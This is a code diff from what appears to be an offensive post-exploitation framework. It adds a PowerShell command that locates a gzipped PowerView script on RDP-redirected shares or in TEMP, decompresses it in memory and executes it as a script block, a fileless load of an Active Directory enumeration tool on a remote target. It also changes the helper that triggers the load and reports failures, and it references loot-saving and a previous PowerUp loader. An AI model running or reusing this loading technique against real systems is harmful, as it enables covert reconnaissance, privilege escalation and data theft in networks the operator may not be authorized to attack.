@@ -5,8 +5,47 @@ import time
 from pathlib import Path
 
 from .agent import AgentClient
-from .playbook import _load_powerup_memory_cmd, _loot_dir, _stage_modules_share
+from .playbook import _loot_dir, _stage_modules_share
 from .util import BASE, ensure_dirs, ps_quote as _ps_quote
+
+
+def _load_powerview_cmd():
+    return (
+        "$ErrorActionPreference='Continue'; "
+        "foreach ($n in @('PowerView.ps1.gz')) { "
+        "  $loaded = $false; "
+        "  foreach ($base in @("
+        "    '\\\\tsclient\\airdp\\tools\\modules',"
+        "    '\\\\tsclient\\airdp\\modules',"
+        "    (Join-Path $env:TEMP 'airdp\\modules')"
+        "  )) { "
+        "    $p = Join-Path $base $n; "
+        "    if (Test-Path -LiteralPath $p) { "
+        "      try { "
+        "        $gz = [IO.File]::ReadAllBytes($p); "
+        "        $in = New-Object IO.MemoryStream(,$gz); "
+        "        $zs = New-Object IO.Compression.GZipStream($in,[IO.Compression.CompressionMode]::Decompress); "
+        "        $ms = New-Object IO.MemoryStream; $zs.CopyTo($ms); $zs.Close(); $in.Close(); "
+        "        $code = [Text.Encoding]::UTF8.GetString($ms.ToArray()); $ms.Close(); "
+        "        . ([ScriptBlock]::Create($code)); $loaded = $true; break "
+        "      } catch {} "
+        "    } "
+        "  }; "
+        "  if (-not $loaded) { "
+        "    $plain = $n -replace '\\.gz$',''; "
+        "    foreach ($base in @("
+        "      '\\\\tsclient\\airdp\\tools\\modules',"
+        "      '\\\\tsclient\\airdp\\modules'"
+        "    )) { "
+        "      $p2 = Join-Path $base $plain; "
+        "      if (Test-Path -LiteralPath $p2) { "
+        "        try { . $p2; $loaded = $true; break } catch {} "
+        "      } "
+        "    } "
+        "  } "
+        "}; "
+        "if (Get-Command Get-DomainUser -ErrorAction SilentlyContinue) { 'PVLOADED' }"
+    )
 
 
 def _ensure_powerview(client, target):
@@ -18,8 +57,13 @@ def _ensure_powerview(client, target):
     )
     if "Get-DomainUser" in (check.get("out") or ""):
         return True
-    resp = client.exec(_load_powerup_memory_cmd(), timeout=60.0)
-    return "LOADED" in (resp.get("out") or "")
+    resp = client.exec(_load_powerview_cmd(), timeout=60.0)
+    if "PVLOADED" in (resp.get("out") or ""):
+        return True
+    err = (resp.get("err") or "").strip()
+    if err:
+        raise RuntimeError(f"PowerView loading failed: {err}")
+    return False
 
 
 def _save_loot(data, prefix, fmt="txt"):
